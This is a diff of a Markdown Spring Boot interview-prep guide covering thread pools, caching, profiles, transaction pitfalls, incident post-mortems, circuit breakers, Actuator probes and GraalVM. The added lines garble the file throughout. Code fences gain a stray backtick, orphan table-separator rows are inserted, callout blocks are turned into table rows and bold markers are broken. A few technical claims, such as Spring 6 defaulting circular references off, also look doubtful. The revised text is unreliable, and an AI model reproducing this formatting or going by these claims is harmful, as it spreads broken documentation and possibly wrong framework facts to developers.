-| **I/O-Bound Tasks** (HTTP, Email, Database) | Network/Socket I/O Wait Time | $\text{corePoolSize} = \text{Target Concurrency}$; $\text{maxPoolSize} = \text{corePoolSize} \times 3$ | $\text{queueCapacity} = \frac{\text{maxPoolSize} \times \text{Avg Wait Time}}{\text{Target SLA}}$ | Thread blocks during I/O; extra threads keep CPU cores utilized while sockets await responses. |
-| **CPU-Bound Tasks** (PDF, Crypto, Parsing) | CPU Core Saturation | $\text{corePoolSize} = N_{\text{CPU}} = \text{Runtime.getRuntime().availableProcessors()}$; $\text{maxPoolSize} = \text{corePoolSize}$ | $\text{queueCapacity} = \text{Large (e.g., 500-1000)}$ | Adding more threads than physical CPU cores causes severe OS context-switching thrashing without throughput gain. |
+| Workload Classification                     | Primary Constraint           | Recommended Pool Sizing Formula                                                                                                         | Queue Capacity Configuration                                                                      | Engineering Rationale                                                                                             |
+| :------------------------------------------ | :--------------------------- | :-------------------------------------------------------------------------------------------------------------------------------------- | :------------------------------------------------------------------------------------------------ | :---------------------------------------------------------------------------------------------------------------- |
+| **I/O-Bound Tasks** (HTTP, Email, Database) | Network/Socket I/O Wait Time | $\text{corePoolSize} = \text{Target Concurrency}$; $\text{maxPoolSize} = \text{corePoolSize} \times 3$                                  | $\text{queueCapacity} = \frac{\text{maxPoolSize} \times \text{Avg Wait Time}}{\text{Target SLA}}$ | Thread blocks during I/O; extra threads keep CPU cores utilized while sockets await responses.                    |
+| **CPU-Bound Tasks** (PDF, Crypto, Parsing)  | CPU Core Saturation          | $\text{corePoolSize} = N\_{\text{CPU}} = \text{Runtime.getRuntime().availableProcessors()}$; $\text{maxPoolSize} = \text{corePoolSize}$ | $\text{queueCapacity} = \text{Large (e.g., 500-1000)}$                                            | Adding more threads than physical CPU cores causes severe OS context-switching thrashing without throughput gain. |
 
-| Pool Saturation Policy | Behavior | Use When |
-|---|---|---|
-| `AbortPolicy` (default) | Throws `RejectedExecutionException` | Never silently lose tasks |
-| `CallerRunsPolicy` | Caller thread runs the task | Backpressure — slow producer |
-| `DiscardPolicy` | Silently discards new task | Best-effort delivery OK |
-| `DiscardOldestPolicy` | Discards oldest queued task | Latest data more important |
+| Pool Saturation Policy  | Behavior                            | Use When                     |
+| ----------------------- | ----------------------------------- | ---------------------------- |
+| `AbortPolicy` (default) | Throws `RejectedExecutionException` | Never silently lose tasks    |
+| `CallerRunsPolicy`      | Caller thread runs the task         | Backpressure — slow producer |
+| `DiscardPolicy`         | Silently discards new task          | Best-effort delivery OK      |
+| `DiscardOldestPolicy`   | Discards oldest queued task         | Latest data more important   |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "If `@Async` uses a proxy like `@Transactional`, does the self-invocation problem also apply?"
@@ -1876,7 +1884,7 @@ Your product catalog service uses `@Cacheable` to cache product data in Redis. A
 
 ##### 3. Standout Technical Answer
 
-```java
+```java`
 @Configuration
 @EnableCaching  // Registers CacheInterceptor and CacheAspect BeanPostProcessor
 public class CacheConfig {
@@ -1975,24 +1983,27 @@ public KeyGenerator sortedListKeyGenerator() {
 }
 ```
 
-| Stage | Component Involved | Cache Operation & Logic | State Mutation & Outcome |
-| :--- | :--- | :--- | :--- |
-| **1. Interception** | `CacheInterceptor.invoke()` | Intercepts `@Cacheable` method invocation | Prepares cache evaluation context |
-| **2. Resolution** | `CacheResolver` | Resolves target `Cache` from configured `CacheManager` (e.g. Redis, Caffeine) | Locates backing cache partition |
-| **3. Key Generation** | `KeyGenerator` | Evaluates SpEL expression or computes default composite hash from method arguments | Generates deterministic cache key |
-| **4a. Cache HIT** | `Cache.get(key)` | Checks cache store; matching value found | **Returns cached value immediately; target method is NOT called** |
-| **4b. Cache MISS** | Method Invocation + `Cache.put()` | Target method executes; result stored in cache via `Cache.put(key, result)` | Returns fresh computed result; populates cache for subsequent callers |
+| Stage                 | Component Involved                | Cache Operation & Logic                                                            | State Mutation & Outcome                                              |
+| :-------------------- | :-------------------------------- | :--------------------------------------------------------------------------------- | :-------------------------------------------------------------------- |
+| **1. Interception**   | `CacheInterceptor.invoke()`       | Intercepts `@Cacheable` method invocation                                          | Prepares cache evaluation context                                     |
+| **2. Resolution**     | `CacheResolver`                   | Resolves target `Cache` from configured `CacheManager` (e.g. Redis, Caffeine)      | Locates backing cache partition                                       |
+| **3. Key Generation** | `KeyGenerator`                    | Evaluates SpEL expression or computes default composite hash from method arguments | Generates deterministic cache key                                     |
+| **4a. Cache HIT**| `Cache.get(key)`                  | Checks cache store; matching value found                                           |**Returns cached value immediately; target method is NOT called**     |
+| **4b. Cache MISS**    | Method Invocation + `Cache.put()` | Target method executes; result stored in cache via `Cache.put(key, result)`        | Returns fresh computed result; populates cache for subsequent callers |
 
+| --- | --- |
+| --- | --- |
+| --- | --- |
 > [!NOTE]
 > **Cache Execution Pipeline:**
-> `Method Invocation` ──► `CacheInterceptor` ──► `KeyGenerator` ──► `Cache.get(key)` ──► `[HIT: Return Value | MISS: Execute Method -> Cache.put(key, result) -> Return Value]`
+| > `Method Invocation` ──► `CacheInterceptor` ──► `KeyGenerator` ──► `Cache.get(key)` ──► `[HIT: Return Value` | MISS: Execute Method -> Cache.put(key, result) -> Return Value]`` |
 
-| Annotation | Cache Check | Method Called | Cache Updated |
-|---|---|---|---|
-| `@Cacheable` | YES (returns cached if hit) | Only on MISS | Yes (on MISS) |
-| `@CachePut` | NO (always calls method) | ALWAYS | Yes (always) |
-| `@CacheEvict` | NO (calls method) | ALWAYS | Yes (removes key) |
-| `@Caching` | Multiple operations combined | Depends | Depends |
+| Annotation    | Cache Check                  | Method Called | Cache Updated     |
+| ------------- | ---------------------------- | ------------- | ----------------- |
+| `@Cacheable`  | YES (returns cached if hit)  | Only on MISS  | Yes (on MISS)     |
+| `@CachePut`   | NO (always calls method)     | ALWAYS        | Yes (always)      |
+| `@CacheEvict` | NO (calls method)            | ALWAYS        | Yes (removes key) |
+| `@Caching`    | Multiple operations combined | Depends       | Depends           |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "If `@Cacheable` is on a method and `@Transactional` is also on the same method — does the cache see the data before or after the transaction commits?"
@@ -2007,7 +2018,7 @@ Your application has three environments: local (H2 in-memory), staging (PostgreS
 
 ##### 3. Standout Technical Answer
 
-```yaml
+```yaml`
 # application.yml — Multi-profile single file (Spring Boot 2.4+)
 spring:
   application:
@@ -2113,7 +2124,7 @@ logging:
     com.example: WARN  # Minimal logging in production
 ```
 
-```java
+```java`
 // Profile-specific beans using @Profile annotation
 @Configuration
 public class DataSourceConfig {
@@ -2174,7 +2185,7 @@ public class StripePaymentGateway implements PaymentGateway {
 ```
 
 **Common Profile Mistakes:**
-```java
+```java`
 // ❌ MISTAKE 1: Activating wrong profile via environment variable
 # SPRING_PROFILES_ACTIVE vs spring.profiles.active — both work but differ in priority:
 # spring.profiles.active (YAML) < SPRING_PROFILES_ACTIVE (env var) < --spring.profiles.active (CLI)
@@ -2207,7 +2218,7 @@ public final class Profiles {
 
 #### ❌ Mistake 1: Using `@Autowired` on Private Fields
 
-```java
+```java`
 // BUG: Field injection — not testable, not immutable, hides bloat
 @Service
 public class OrderService {
@@ -2222,7 +2233,7 @@ public class OrderService {
 
 💥 **Why It Fails:** Cannot unit test without starting Spring or using reflection. Fields cannot be `final`. 10-15 field injections accumulate silently, indicating a God class.
 
-```java
+```java`
 // FIX: Constructor injection with Lombok
 @Service
 @RequiredArgsConstructor
@@ -2238,7 +2249,7 @@ public class OrderService {
 
 #### ❌ Mistake 2: `@Transactional` on Private Methods
 
-```java
+```java`
 // BUG: @Transactional on private method — COMPLETELY IGNORED
 @Service
 public class OrderService {
@@ -2255,7 +2266,7 @@ public class OrderService {
 
 💥 **Why It Fails:** Spring's CGLIB proxy generates a subclass that can only override `public` and `protected` non-final methods. Private methods are invisible to the proxy. The `@Transactional` annotation is silently ignored.
 
-```java
+```java`
 // FIX: Make the method public (or protected), or extract to a new @Service bean
 @Transactional
 public void saveOrder(Order order) {  // Public → proxy can intercept
@@ -2269,7 +2280,7 @@ public void saveOrder(Order order) {  // Public → proxy can intercept
 
 #### ❌ Mistake 3: Catching RuntimeException Inside `@Transactional` Method
 
-```java
+```java`
 // BUG: Exception caught — Spring never sees it — NO ROLLBACK!
 @Transactional
 public void transferMoney(Account from, Account to, BigDecimal amount) {
@@ -2287,7 +2298,7 @@ public void transferMoney(Account from, Account to, BigDecimal amount) {
 
 💥 **Why It Fails:** Spring's transaction interceptor rolls back ONLY when an exception propagates out of the method. Catching it prevents rollback; the partial state (debit without credit) commits.
 
-```java
+```java`
 // FIX: Re-throw, or configure rollbackFor for checked exceptions
 @Transactional(rollbackFor = InsufficientFundsException.class)
 public void transferMoney(Account from, Account to, BigDecimal amount)
@@ -2305,7 +2316,7 @@ public void transferMoney(Account from, Account to, BigDecimal amount)
 
 #### ❌ Mistake 4: Using `ddl-auto: update` in Production
 
-```yaml
+```yaml`
 # CATASTROPHIC BUG: Hibernate auto-DDL in production
 spring:
   jpa:
@@ -2315,7 +2326,7 @@ spring:
 
 💥 **Why It Fails:** `update` compares entity classes with the live schema and executes `ALTER TABLE` statements. On a 100M-row table, `ALTER TABLE ADD COLUMN` acquires an exclusive lock blocking all reads/writes for hours. Additionally, `update` can never remove columns — schema and entities diverge over time.
 
-```yaml
+```yaml`
 # FIX: Flyway migrations + validate-only
 spring:
   jpa:
@@ -2334,7 +2345,7 @@ spring:
 
 #### ❌ Mistake 5: `@Autowired ApplicationContext` to Get Beans Programmatically
 
-```java
+```java`
 // BAD: Programmatic bean lookup breaks Dependency Injection principles
 @Service
 public class OrderService {
@@ -2351,7 +2362,7 @@ public class OrderService {
 
 💥 **Why It Fails:** This is the Service Locator anti-pattern. The class depends on the IoC container itself, making it impossible to test without a Spring context. Dependencies are hidden — callers cannot know what the class needs without reading its implementation.
 
-```java
+```java`
 // FIX: Inject PaymentClient directly via constructor
 @Service
 @RequiredArgsConstructor
@@ -2369,7 +2380,7 @@ public class OrderService {
 
 #### ❌ Mistake 6: `@PostConstruct` Calling `@Transactional` Methods
 
-```java
+```java`
 // BUG: @Transactional call inside @PostConstruct = NO TRANSACTION
 @Service
 public class CacheWarmer {
@@ -2390,7 +2401,7 @@ public class CacheWarmer {
 
 💥 **Why It Fails:** `@PostConstruct` fires at Step 6. AOP proxies (including `@Transactional`) are created at Step 9. When `@PostConstruct` calls a `@Transactional` method via `this`, `this` is still the raw unproxied object.
 
-```java
+```java`
 // FIX: Use ApplicationRunner (fires AFTER all Step 9s — beans are fully proxied)
 @Component
 public class CacheWarmer implements ApplicationRunner {
@@ -2407,21 +2418,21 @@ public class CacheWarmer implements ApplicationRunner {
 
 #### ❌ Mistake 7: Not Configuring `spring.jpa.open-in-view=false`
 
-```yaml
+```yaml`
 # BUG: Spring Boot default — OSIV keeps DB connection open for entire HTTP request!
 # spring.jpa.open-in-view=true  ← Spring Boot DEFAULT (even in Boot 3.x!)
 ```
 
 💥 **Why It Fails:** Open Session In View (OSIV) keeps the Hibernate session (and the database connection!) open from the start of the HTTP request to the end, including the serialization phase. This means a DB connection is held while JSON serialization runs, caching layers are queried, template engines render, etc. — massively inflating connection pool utilization.
 
-```yaml
+```yaml`
 # FIX: Disable OSIV and use proper service-layer transactions
 spring:
   jpa:
     open-in-view: false  # ← Always set this explicitly in production!
 ```
 
-```java
+```java`
 // After disabling OSIV, move all data access inside @Transactional service methods:
 @Service
 @Transactional(readOnly = true)
@@ -2457,7 +2468,7 @@ A fintech company's payment gateway froze under peak Black Friday traffic. All 2
 - Post-mortem: 33 minutes of complete unavailability
 
 **Root Cause Analysis:**
-```java
+```java`
 // The problematic code: @Transactional at the CONTROLLER level!
 @RestController
 public class PaymentController {
@@ -2483,14 +2494,14 @@ public class PaymentController {
 ```
 
 **The Immediate Fix (Deployed During Incident):**
-```yaml
+```yaml`
 # Temporary: Increase pool size to handle peak load
 spring.datasource.hikari.maximum-pool-size: 40
 spring.datasource.hikari.connection-timeout: 5000  # Fail fast → 503 instead of 30s timeout
 ```
 
 **The Permanent Fix:**
-```java
+```java`
 // Move @Transactional to service layer — narrowest possible scope!
 @RestController
 public class PaymentController {
@@ -2533,7 +2544,7 @@ public class PaymentService {
 **The Incident:** After a "performance optimization" deployment that changed all JPA associations from `EAGER` to `LAZY`, the checkout API started returning 500 errors for every request. The error: `org.hibernate.LazyInitializationException: could not initialize proxy [com.example.OrderItem#1] - no Session`.
 
 **Root Cause Analysis:**
-```java
+```java`
 @Entity
 public class Order {
     @OneToMany(fetch = FetchType.LAZY)  // Changed from EAGER to LAZY
@@ -2565,7 +2576,7 @@ public class OrderController {
 ```
 
 **The Fix:**
-```java
+```java`
 @Service
 public class OrderService {
 
@@ -2612,10 +2623,10 @@ public interface OrderRepository extends JpaRepository<Order, Long> {
 **The Incident:** After upgrading from Spring Boot 3.0 to 3.1 / Spring Security 6.1, all cross-origin API calls from the React frontend failed. The browser console showed: `Access to fetch at 'https://api.example.com' from origin 'https://app.example.com' has been blocked by CORS policy: No 'Access-Control-Allow-Origin' header is present on the requested resource.`
 
 **Root Cause Analysis:**
-Spring Security 6.1 changed `AuthorizationFilter` ordering. It now runs **before** the `CorsFilter` in the filter chain. CORS preflight `OPTIONS` requests carry no `Authorization` header (by browser spec). The new `AuthorizationFilter` evaluates `anyRequest().authenticated()` → `OPTIONS` has no credentials → **403 Forbidden**. The browser never receives the `Access-Control-Allow-Origin` header (because the request was blocked before CORS headers were added) → `CORS error` in browser console (misleading — the real error is 403).
+Spring Security 6.1 changed `AuthorizationFilter` ordering. It now runs **before**the `CorsFilter` in the filter chain. CORS preflight `OPTIONS` requests carry no `Authorization` header (by browser spec). The new `AuthorizationFilter` evaluates `anyRequest().authenticated()` → `OPTIONS` has no credentials →**403 Forbidden**. The browser never receives the `Access-Control-Allow-Origin` header (because the request was blocked before CORS headers were added) → `CORS error` in browser console (misleading — the real error is 403).
 
 **The Fix:**
-```java
+```java`
 @Bean
 public SecurityFilterChain filterChain(HttpSecurity http) throws Exception {
     return http
@@ -2665,7 +2676,7 @@ public CorsConfigurationSource corsConfigSource() {
 **Root Cause:** `ShoppingCart` was annotated `@Scope("prototype")` but injected into a singleton `CheckoutService` via constructor. The prototype was created once (at singleton construction) and shared forever.
 
 **The Fix:**
-```java
+```java`
 // Solution: ObjectProvider<ShoppingCart> — creates new instance on each getObject() call
 @Service
 public class CheckoutService {
@@ -2693,7 +2704,7 @@ public class CheckoutService {
 Spring 6 enables `spring.main.allow-circular-references=false` by default. In Spring 5, circular dependencies via setter/field injection were allowed (using "early object references"). Spring 6 blocks them entirely.
 
 **The Fix:**
-```java
+```java`
 // WRONG (circular dependency):
 @Service public class OrderService {
     @Autowired private PaymentService paymentService;  // A depends on B
@@ -2731,7 +2742,7 @@ Spring 6 enables `spring.main.allow-circular-references=false` by default. In Sp
 
 ### Section 4: Spring Boot Performance Optimization Reference
 
-```yaml
+```yaml`
 # Production-Hardened application.yml Template
 spring:
   application:
@@ -2805,7 +2816,7 @@ You need to send a welcome email, grant loyalty points, and trigger analytics tr
 
 ##### 3. Standout Technical Answer
 
-```java
+```java`
 // Step 1: Define the event (a plain record or class)
 public record UserRegisteredEvent(String userId, String email, String name, Instant registeredAt) {}
 
@@ -2887,18 +2898,18 @@ public class TransactionalEventListener_Example {
 }
 ```
 
-*Code Walkthrough:*
+* Code Walkthrough:*
 1. **`ApplicationEventPublisher.publishEvent()`** — Spring's built-in event bus. The publisher knows nothing about listeners. Adding a new listener requires ZERO changes to `UserService`.
 2. **`@EventListener` (synchronous)** — Runs in the publisher's thread within the same transaction. Exception propagates to the publisher, rolling back the transaction.
 3. **`@Async @EventListener`** — Offloads to a separate thread. Fire-and-forget. Does not affect the publishing transaction.
 4. **`@TransactionalEventListener(AFTER_COMMIT)`** — Fires after the transaction commits. Guarantees the listener only runs if the data was actually saved. Critical for event-driven workflows where downstream services query the DB.
 
-| Event Dispatch | Thread | Transaction Context | Exception Propagation |
-|---|---|---|---|
-| `@EventListener` (sync) | Publisher's thread | Same as publisher | Propagates to publisher |
-| `@Async @EventListener` | Executor thread | None | AsyncUncaughtExceptionHandler |
-| `@TransactionalEventListener(AFTER_COMMIT)` | Publisher's thread | New (if needed) | Does NOT propagate |
-| `@TransactionalEventListener(BEFORE_COMMIT)` | Publisher's thread | Same as publisher | Propagates (rolls back) |
+| Event Dispatch                               | Thread             | Transaction Context | Exception Propagation         |
+| -------------------------------------------- | ------------------ | ------------------- | ----------------------------- |
+| `@EventListener` (sync)                      | Publisher's thread | Same as publisher   | Propagates to publisher       |
+| `@Async @EventListener`                      | Executor thread    | None                | AsyncUncaughtExceptionHandler |
+| `@TransactionalEventListener(AFTER_COMMIT)`  | Publisher's thread | New (if needed)     | Does NOT propagate            |
+| `@TransactionalEventListener(BEFORE_COMMIT)` | Publisher's thread | Same as publisher   | Propagates (rolls back)       |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "If `@TransactionalEventListener(AFTER_COMMIT)` throws an exception, what happens to the committed data?"
@@ -2918,7 +2929,7 @@ You need to configure 15 properties for a payment gateway client: URL, timeout, 
 
 ##### 3. Standout Technical Answer
 
-```yaml
+```yaml`
 # application.yml
 payment:
   gateway:
@@ -2939,7 +2950,7 @@ payment:
       evict-idle-connections-after-s: 60
 ```
 
-```java
+```java`
 // ✅ @ConfigurationProperties — maps entire prefix to type-safe POJO
 @ConfigurationProperties(prefix = "payment.gateway")
 @Validated  // Enables JSR-303 validation — throws at startup if invalid!
@@ -2999,7 +3010,7 @@ public class PaymentGatewayClient {
 ```
 
 **`@Value` vs `@ConfigurationProperties` — When Each Is Appropriate:**
-```java
+```java`
 // @Value — appropriate for a SINGLE simple property injection
 @Service
 public class FeatureFlagService {
@@ -3014,14 +3025,14 @@ public class FeatureFlagService {
 // Rule of thumb: ≥3 related properties → use @ConfigurationProperties
 ```
 
-| Feature | `@Value` | `@ConfigurationProperties` |
-|---|---|---|
-| Type safety | Limited (SpEL, primitives) | Full (nested POJOs, records) |
-| Validation | Manual | `@Validated` + JSR-303 at startup |
-| Refactoring | Error-prone (string keys) | IDE-safe (Java fields) |
-| IDE metadata | Limited | Full (spring-configuration-processor) |
-| Relaxed binding | No | Yes (`base-url` → `baseUrl`, `BASE_URL`) |
-| Default values | `@Value("${key:default}")` | Field initializer |
+| Feature         | `@Value`                   | `@ConfigurationProperties`               |
+| --------------- | -------------------------- | ---------------------------------------- |
+| Type safety     | Limited (SpEL, primitives) | Full (nested POJOs, records)             |
+| Validation      | Manual                     | `@Validated` + JSR-303 at startup        |
+| Refactoring     | Error-prone (string keys)  | IDE-safe (Java fields)                   |
+| IDE metadata    | Limited                    | Full (spring-configuration-processor)    |
+| Relaxed binding | No                         | Yes (`base-url` → `baseUrl`, `BASE_URL`) |
+| Default values  | `@Value("${key:default}")` | Field initializer                        |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "If `STRIPE_API_KEY` environment variable is empty in production, will Spring fail at startup or at runtime when the payment gateway is first called?"
@@ -3041,7 +3052,7 @@ Your order service calls an external inventory API that has intermittent failure
 
 ##### 3. Standout Technical Answer
 
-```java
+```java`
 // Configuration
 @Configuration
 @EnableRetry  // Activates @Retryable AOP processing
@@ -3118,18 +3129,21 @@ public class InventoryClient {
 }
 ```
 
-| State | Ingress Request Handling | Transition Trigger / Metric Condition | Next State Transition | Failure Mitigation & Circuit Protection |
-| :--- | :--- | :--- | :--- | :--- |
-| **`CLOSED`** | **All requests pass through** to the downstream service; metrics recorded in sliding window. | Failure rate exceeds configured threshold (e.g. $>50\%$ failures in window). | ──► **`OPEN`** | Normal healthy operation. |
-| **`OPEN`** | **Fast-fails all requests immediately** without touching downstream service (`CallNotPermittedException`). | Wait duration timer expires (e.g. 30 seconds wait window). | ──► **`HALF_OPEN`** | Protects struggling downstream service from cascading failure and resource exhaustion; routes to fallback method. |
-| **`HALF_OPEN`** | **Allows a limited probe of test requests** (e.g. 5 trial calls) to evaluate downstream health. | If failure rate $\ge 50\%$, trips back to **`OPEN`**; if failure rate $< 50\%$, resets to **`CLOSED`**. | ──► **`OPEN`** or **`CLOSED`** | Safely detects whether downstream service has recovered before restoring full traffic. |
+| --- | --- |
+| State           | Ingress Request Handling                                                                                  | Transition Trigger / Metric Condition                                                                  | Next State Transition        | Failure Mitigation & Circuit Protection                                                                           |
+| :-------------- | :-------------------------------------------------------------------------------------------------------- | :----------------------------------------------------------------------------------------------------- | :--------------------------- | :---------------------------------------------------------------------------------------------------------------- |
+| **`CLOSED`**|**All requests pass through**to the downstream service; metrics recorded in sliding window.               | Failure rate exceeds configured threshold (e.g. $>50\%$ failures in window).                           | ──►**`OPEN`**                | Normal healthy operation.                                                                                         |
+| **`OPEN`**|**Fast-fails all requests immediately**without touching downstream service (`CallNotPermittedException`). | Wait duration timer expires (e.g. 30 seconds wait window).                                             | ──►**`HALF_OPEN`**           | Protects struggling downstream service from cascading failure and resource exhaustion; routes to fallback method. |
+| **`HALF_OPEN`**|**Allows a limited probe of test requests**(e.g. 5 trial calls) to evaluate downstream health.            | If failure rate $\ge 50\%$, trips back to**`OPEN`**; if failure rate $< 50\%$, resets to **`CLOSED`**. | ──► **`OPEN`**or**`CLOSED`** | Safely detects whether downstream service has recovered before restoring full traffic.                            |
 
+| --- | --- |
+| --- | --- |
 > [!IMPORTANT]
 > **Circuit Breaker State Transition Pipeline:**
-> `[CLOSED: Normal Flow]` ──(Failure Rate > 50%)──► `[OPEN: Immediate Fallback]` ──(Wait 30s Window)──► `[HALF_OPEN: 5 Trial Calls]` ──(Recovered: CLOSED | Failed: OPEN)
+| > `[CLOSED: Normal Flow]` ──(Failure Rate > 50%)──► `[OPEN: Immediate Fallback]` ──(Wait 30s Window)──► `[HALF_OPEN: 5 Trial Calls]` ──(Recovered: CLOSED | Failed: OPEN) |
 
 **Metrics & Monitoring:**
-```java
+```java`
 // Expose circuit breaker metrics to Prometheus (via Spring Actuator)
 // management.endpoints.web.exposure.include=health,metrics,prometheus
 // Metrics auto-registered when spring-boot-starter-actuator + resilience4j-micrometer on classpath
@@ -3142,11 +3156,11 @@ public class InventoryClient {
 // Alert: circuit breaker OPEN for > 60 seconds → escalate
 ```
 
-| Circuit State | Behavior | When Entered | Duration |
-|---|---|---|---|
-| CLOSED (normal) | All calls pass through | Default / after recovery | Until failure rate > threshold |
-| OPEN (tripping) | All calls return exception immediately | Failure rate > threshold | `waitDurationInOpenState` (30s) |
-| HALF_OPEN (testing) | Limited test calls pass through | After wait duration | Until test calls succeed/fail |
+| Circuit State       | Behavior                               | When Entered             | Duration                        |
+| ------------------- | -------------------------------------- | ------------------------ | ------------------------------- |
+| CLOSED (normal)     | All calls pass through                 | Default / after recovery | Until failure rate > threshold  |
+| OPEN (tripping)     | All calls return exception immediately | Failure rate > threshold | `waitDurationInOpenState` (30s) |
+| HALF_OPEN (testing) | Limited test calls pass through        | After wait duration      | Until test calls succeed/fail   |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "If `@Retryable` and `@CircuitBreaker` are both on the same method, which wraps which — and does retry run before or after the circuit breaker check?"
@@ -3166,7 +3180,7 @@ Your read-heavy product catalog service runs the same 3 queries for every API re
 
 ##### 3. Standout Technical Answer
 
-```java
+```java`
 @Service
 @Transactional(readOnly = true)  // Default for ALL methods — override with @Transactional for writes
 @RequiredArgsConstructor
@@ -3279,12 +3293,12 @@ public interface ProductRepository extends JpaRepository<Product, Long> {
    → Critical for batch read operations loading thousands of records
 ```
 
-| Optimization | Without `readOnly` | With `readOnly` |
-|---|---|---|
-| Dirty checking | ALL entities snapshotted and compared | No snapshots, no comparison |
-| Flush mode | `AUTO` (flush before queries) | `NEVER` |
-| JDBC hint | Standard connection | `setReadOnly(true)` → potential replica routing |
-| Accidental write detection | No (writes silently executed) | FlushMode.NEVER prevents accidental writes |
+| Optimization               | Without `readOnly`                    | With `readOnly`                                 |
+| -------------------------- | ------------------------------------- | ----------------------------------------------- |
+| Dirty checking             | ALL entities snapshotted and compared | No snapshots, no comparison                     |
+| Flush mode                 | `AUTO` (flush before queries)         | `NEVER`                                         |
+| JDBC hint                  | Standard connection                   | `setReadOnly(true)` → potential replica routing |
+| Accidental write detection | No (writes silently executed)         | FlushMode.NEVER prevents accidental writes      |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "You use `@Transactional(readOnly = true)` but then call a `@Modifying @Query` to update records. What happens?"
@@ -3299,7 +3313,7 @@ Your Kubernetes deployment restarts pods unnecessarily when they're processing l
 
 ##### 3. Standout Technical Answer
 
-```yaml
+```yaml`
 # application.yml — Kubernetes-optimized Actuator configuration
 management:
   endpoint:
@@ -3330,7 +3344,7 @@ management:
       enabled: true
 ```
 
-```yaml
+```yaml`
 # kubernetes deployment.yaml — Probe configuration
 spec:
   containers:
@@ -3362,7 +3376,7 @@ spec:
         # Liveness + Readiness probes do NOT start until startupProbe succeeds!
 ```
 
-```java
+```java`
 // Custom Health Indicator for Redis with circuit breaker awareness
 @Component("redis")  // Name matches management.endpoint.health.group.readiness.include
 @RequiredArgsConstructor
@@ -3444,11 +3458,11 @@ STARTUP probe answers: "Has the application finished starting?"
   - Use for: apps with slow JVM startup (Spring Boot 3 with many beans: 30-120s)
 ```
 
-| Probe | Failure Action | Include External Deps | Use For |
-|---|---|---|---|
-| Liveness | Restart pod | ❌ No | JVM health, deadlock detection |
-| Readiness | Remove from load balancer | ✅ Yes | DB, cache, downstream service health |
-| Startup | Kill pod (if never succeeds) | ⚠️ Minimal | Slow startup apps |
+| Probe     | Failure Action               | Include External Deps | Use For                              |
+| --------- | ---------------------------- | --------------------- | ------------------------------------ |
+| Liveness  | Restart pod                  | ❌ No                  | JVM health, deadlock detection       |
+| Readiness | Remove from load balancer    | ✅ Yes                 | DB, cache, downstream service health |
+| Startup   | Kill pod (if never succeeds) | ⚠️ Minimal            | Slow startup apps                    |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "Your liveness probe is configured to hit `/actuator/health`. A transient PostgreSQL connection failure causes all pods' liveness probes to return DOWN. What happens?"
@@ -3465,18 +3479,18 @@ Your team wants to deploy Spring Boot microservices as GraalVM Native Images to 
 
 > [!NOTE]
 > **GraalVM Native Image Build Pipeline (Spring Boot 3)**:
-> `Source Code + Spring Context` ➔ **Phase 1: Spring AOT Engine** `[spring-boot-maven-plugin:process-aot]` ➔ **Phase 2: Metadata & Hint Synthesis** `[reflect-config.json, proxy-config.json, resource-config.json]` ➔ **Phase 3: GraalVM Substrate VM Compiler** `[native-image (Closed-World Analysis & Points-To Engine)]` ➔ **Phase 4: ELF Native Binary Generation** ➔ **Phase 5: Sub-100ms Instant Runtime Execution**
+> `Source Code + Spring Context` ➔ **Phase 1: Spring AOT Engine**`[spring-boot-maven-plugin:process-aot]` ➔**Phase 2: Metadata & Hint Synthesis**`[reflect-config.json, proxy-config.json, resource-config.json]` ➔**Phase 3: GraalVM Substrate VM Compiler**`[native-image (Closed-World Analysis & Points-To Engine)]` ➔**Phase 4: ELF Native Binary Generation**➔**Phase 5: Sub-100ms Instant Runtime Execution**
 
-| Pipeline Phase | Primary Engine / Tool | Core Operations & Transformations | Runtime Implication |
-| :--- | :--- | :--- | :--- |
-| **1. Source Inspection & AOT Optimization** | Spring Boot AOT Plugin (`spring-boot-maven-plugin:process-aot`) | • Evaluates `@Configuration` classes ahead of time<br>• Synthesizes direct Java source code replacing CGLIB proxies<br>• Converts classpath scanning into explicit `BeanDefinition` method calls | Eliminates CGLIB bytecode generation, dynamic classloader scanning, and runtime reflection lookup. |
-| **2. Reflection & Native Hint Generation** | Spring AOT Reachability Engine | • Emits `reflect-config.json` registering reachable classes/methods<br>• Emits `proxy-config.json` for JDK dynamic interfaces<br>• Bundles `resource-config.json` for embedded classpath resources<br>• Emits serialization and JNI bindings | Guarantees all dynamic reflection paths pass GraalVM's closed-world analysis without runtime failures. |
-| **3. Closed-World Static Analysis** | GraalVM Substrate VM (`native-image`) | • **Closed-World Assumption**: Analyzes reachable call graphs from `main()`<br>• **Points-To Analysis**: Traces pointer flow and object allocations<br>• **Dead-Code Elimination**: Strips unreferenced classes, methods, and JARs | Produces an ultra-lean binary containing only executed machine instructions. |
-| **4. Native Machine Code Compilation** | Native Image LLVM / C++ Compiler Backend | • Compiles bytecode directly into architecture-specific machine code (ELF / Mach-O / PE)<br>• Embeds Substrate VM runtime (GC, thread scheduler, signal handlers)<br>• Writes single self-contained executable (~$50\text{MB} - 100\text{MB}$) | No external JVM required; runs as a bare-metal Linux/container process. |
-| **5. Production Runtime Execution** | Substrate VM Runtime | • Instant container cold-start ($50\text{ms} - 200\text{ms}$ vs $5\text{s} - 15\text{s}$ JVM)<br>• Tiny initial memory footprint ($50\text{MB} - 100\text{MB}$ RSS vs $300\text{MB} - 600\text{MB}$ JVM)<br>• Zero JIT warmup tiering or dynamic de-optimization | Ideal for Kubernetes scale-to-zero, serverless functions, and high-density microservice pods. |
+| Pipeline Phase                              | Primary Engine / Tool                                           | Core Operations & Transformations                                                                                                                                                                                                                                | Runtime Implication                                                                                    |
+| :------------------------------------------ | :-------------------------------------------------------------- | :--------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | :----------------------------------------------------------------------------------------------------- |
+| **1. Source Inspection & AOT Optimization** | Spring Boot AOT Plugin (`spring-boot-maven-plugin:process-aot`) | • Evaluates `@Configuration` classes ahead of time<br>• Synthesizes direct Java source code replacing CGLIB proxies<br>• Converts classpath scanning into explicit `BeanDefinition` method calls                                                                 | Eliminates CGLIB bytecode generation, dynamic classloader scanning, and runtime reflection lookup.     |
